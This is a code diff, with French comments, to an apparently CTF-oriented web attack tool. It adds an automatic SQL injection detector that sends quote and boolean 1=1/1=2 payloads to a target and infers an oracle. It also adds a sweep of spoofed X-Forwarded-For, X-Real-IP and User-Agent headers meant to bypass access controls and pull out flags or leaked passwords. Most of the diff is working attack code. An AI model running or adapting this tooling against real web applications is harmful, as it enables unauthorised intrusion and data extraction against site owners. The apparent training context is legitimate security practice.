@@ -144,6 +144,85 @@ def build_payload(wrapper: str, base: str, cond: str) -> str:
     return tmpl.format(base=base, cond=cond)
 
 
+SQL_ERROR_SIGNATURES = re.compile(
+    r"SQL syntax.*MySQL|Warning.*\bmysqli?\b|valid MySQL result|MySqlException|"
+    r"PostgreSQL.*ERROR|pg_query\(\)|supplied argument is not a valid PostgreSQL|"
+    r"SQLite3?::|SQLSTATE\[|sqlite3\.OperationalError|unrecognized token|near \"|"
+    r"Unclosed quotation mark|Microsoft OLE DB Provider for SQL Server|"
+    r"ORA-[0-9]{5}|SQL command not properly ended|Syntax error.*query expression",
+    re.I,
+)
+
+
+async def sqli_auto_detect(
+    *, url_template: str, method: str, data_template: str | None,
+    headers: dict | None, cookie: str | None, base_value: str = "1",
+    via_caido: bool = False, request_timeout: float = 10.0,
+) -> dict:
+    """Essaie TOUT (signature d'erreur, puis chaque wrapper booléen connu)
+    au lieu de demander à l'utilisateur de deviner/choisir le bon à la main
+    avant même de pouvoir commencer -- c'était le principal reproche sur les
+    "options avancées" du module SQLi."""
+    async with make_client(via_caido, timeout=request_timeout) as client:
+        probe_payload = base_value + "'"
+        url = url_template.replace("{PAYLOAD}", probe_payload)
+        data = data_template.replace("{PAYLOAD}", probe_payload) if data_template else None
+        resp, _, _ = await send_request(client, url, method, data, headers, cookie, request_timeout)
+        if resp is not None:
+            m = SQL_ERROR_SIGNATURES.search(resp.text)
+            if m:
+                return {
+                    "mode": "error_based",
+                    "verdict": f'Erreur SQL déclenchée avec un simple quote -- signature : "{m.group(0)}". '
+                               "Injectable en error-based (pas besoin de wrapper booléen ici).",
+                    "evidence": resp.text[max(0, m.start() - 80):m.end() + 80],
+                    "wrapper": None, "oracle_mode": None,
+                }
+
+        attempts = []
+        for name in BOOLEAN_WRAPPERS:
+            true_payload = build_payload(name, base_value, "1=1")
+            false_payload = build_payload(name, base_value, "1=2")
+            url_t = url_template.replace("{PAYLOAD}", true_payload)
+            url_f = url_template.replace("{PAYLOAD}", false_payload)
+            data_t = data_template.replace("{PAYLOAD}", true_payload) if data_template else None
+            data_f = data_template.replace("{PAYLOAD}", false_payload) if data_template else None
+            resp_t, _, err_t = await send_request(client, url_t, method, data_t, headers, cookie, request_timeout)
+            resp_f, _, err_f = await send_request(client, url_f, method, data_f, headers, cookie, request_timeout)
+            if resp_t is None or resp_f is None:
+                attempts.append({"wrapper": name, "note": f"erreur réseau: {err_t or err_f}"})
+                continue
+            len_t, len_f = len(resp_t.text), len(resp_f.text)
+            status_t, status_f = resp_t.status_code, resp_f.status_code
+            words_t, words_f = set(resp_t.text.split()), set(resp_f.text.split())
+            only_true = [w for w in (words_t - words_f) if 3 <= len(w) <= 40]
+            diff_len = abs(len_t - len_f)
+            attempts.append({
+                "wrapper": name, "len_true": len_t, "len_false": len_f,
+                "status_true": status_t, "status_false": status_f, "diff_len": diff_len,
+                "marker_candidate": only_true[0] if only_true else None,
+            })
+            if status_t != status_f or diff_len > 0:
+                oracle_mode = "status_diff" if status_t != status_f else ("marker_present" if only_true else "length_diff")
+                return {
+                    "mode": "boolean_based",
+                    "verdict": f"Wrapper trouvé automatiquement : {name} (oracle : {oracle_mode}) -- "
+                               "différence nette entre 1=1 et 1=2.",
+                    "wrapper": name, "oracle_mode": oracle_mode,
+                    "true_status": status_t, "true_len": len_t, "false_len": len_f,
+                    "true_marker": only_true[0] if only_true else None,
+                    "attempts": attempts,
+                }
+
+    return {
+        "mode": None,
+        "verdict": "Aucun wrapper ni signature d'erreur ne distingue 1=1 de 1=2 -- ce champ ne semble "
+                   "pas injectable (ou une protection filtre les caractères), ou la page change à "
+                   "chaque chargement (horodatage, jeton...) et brouille la comparaison.",
+        "wrapper": None, "oracle_mode": None, "attempts": attempts,
+    }
+
+
 @dataclass
 class ExtractProgress:
     extracted: str = ""
@@ -310,6 +389,69 @@ _HINT_RE = re.compile(
     r"\s*(?:de validation)?\s*(?:is|:|est)?\s*[:\-]?\s*([^\s][^\n]{2,80})",
     re.I,
 )
+_HINT_SENTENCE_RE = re.compile(r"\b(you|because|should|this|please|your|that|have|are|with)\b", re.I)
+
+
+_BYPASS_HEADER_SETS: list[dict[str, str]] = [
+    {"X-Forwarded-For": "127.0.0.1"},
+    {"X-Forwarded-For": "192.168.1.1"},
+    {"X-Forwarded-For": "10.0.0.1"},
+    {"X-Forwarded-For": "localhost"},
+    {"X-Real-IP": "127.0.0.1"},
+    {"X-Originating-IP": "127.0.0.1"},
+    {"X-Client-IP": "127.0.0.1"},
+    {"X-Forwarded-Host": "localhost"},
+    {"User-Agent": "admin"},
+    {"User-Agent": "Googlebot/2.1 (+http://www.google.com/bot.html)"},
+    {"User-Agent": "curl/7.68.0"},
+]
+
+
+async def bypass_sweep(url: str, cookie: str | None = None, via_caido: bool = False) -> dict:
+    """Essaie d'un coup les en-têtes de contournement les plus courants en
+    CTF (IP interne via X-Forwarded-For/X-Real-IP/X-Client-IP, User-Agent
+    admin/bot/curl) au lieu de les cocher un par un à la main -- compare
+    chaque réponse à une requête de référence sans en-tête spécial."""
+    async with make_client(via_caido) as client:
+        base_resp, _, _ = await send_request(client, url, "GET", None, None, cookie)
+        base_status = base_resp.status_code if base_resp else None
+        base_len = len(base_resp.text) if base_resp else None
+
+        results = []
+        for hdrs in _BYPASS_HEADER_SETS:
+            resp, _, err = await send_request(client, url, "GET", None, hdrs, cookie)
+            if resp is None:
+                results.append({"headers": hdrs, "error": err})
+                continue
+            found = find_flag_hints(resp.text)
+            differs = resp.status_code != base_status or len(resp.text) != base_len
+            results.append({
+                "headers": hdrs, "status": resp.status_code, "length": len(resp.text),
+                "differs_from_baseline": differs, "flags": found["flags"], "hints": found["hints"],
+            })
+
+    # un hint peut apparaître dans TOUTES les réponses (texte générique de la
+    # page) -- seul un hint qui diffère aussi de la baseline est un vrai
+    # signal, sinon le premier essai "qui diffère" prenait le pas sur celui
+    # qui contient en fait la vraie réponse (bug vérifié en pratique : sur
+    # ch68, X-Forwarded-For 127.0.0.1 diffère sans contenir le mot de passe,
+    # alors que 192.168.1.1 le contient -- le second doit gagner).
+    promising = [r for r in results if r.get("differs_from_baseline") and (r.get("flags") or r.get("hints") or True)]
+    flag_hit = next((r for r in promising if r.get("flags")), None)
+    hint_hit = next((r for r in promising if r.get("hints")), None)
+    if flag_hit:
+        verdict = f"Flag trouvé avec {flag_hit['headers']} : {flag_hit['flags'][0]}"
+    elif hint_hit:
+        verdict = f"Indice trouvé avec {hint_hit['headers']} : {' / '.join(hint_hit['hints'])}"
+    elif promising:
+        best = promising[0]
+        verdict = (f"Différence trouvée avec {best['headers']} -- statut {base_status}->{best['status']}, "
+                   f"longueur {base_len}->{best['length']}. Regarde ses hints/flags.")
+    else:
+        verdict = ("Aucun des en-têtes courants testés ne change la réponse -- essaie une valeur précise "
+                   "à la main (ci-dessus), ou ce n'est pas la bonne piste pour ce point.")
+    return {"verdict": verdict, "baseline": {"status": base_status, "length": base_len},
+            "promising": promising, "results": results}
 
 
 def find_flag_hints(text: str) -> dict:
@@ -325,7 +467,18 @@ def find_flag_hints(text: str) -> dict:
     clean = re.sub(r"<!--|-->", " ", text)
     clean = re.sub(r"<[^>]+>", " ", clean)
     clean = re.sub(r"[ \t]+", " ", clean)
-    hints = [m.group(0).strip() for m in _HINT_RE.finditer(clean)]
+    hints = []
+    for m in _HINT_RE.finditer(clean):
+        value = m.group(2).strip()
+        # un mot de passe/flag divulgué est un token court et dense -- un
+        # match qui dérive sur une phrase normale (ex: le label HTML
+        # générique "Password:" suivi d'une phrase d'aide sans rapport,
+        # présente même SANS la faille) n'est pas un indice utile et noie
+        # les vrais (vérifié en pratique : le sweep de contournement d'en-tête
+        # sur ch68 classait ce faux indice avant le vrai mot de passe).
+        if len(value.split()) > 4 or _HINT_SENTENCE_RE.search(value):
+            continue
+        hints.append(m.group(0).strip())
     return {"flags": flags, "hints": hints[:5]}
 
 
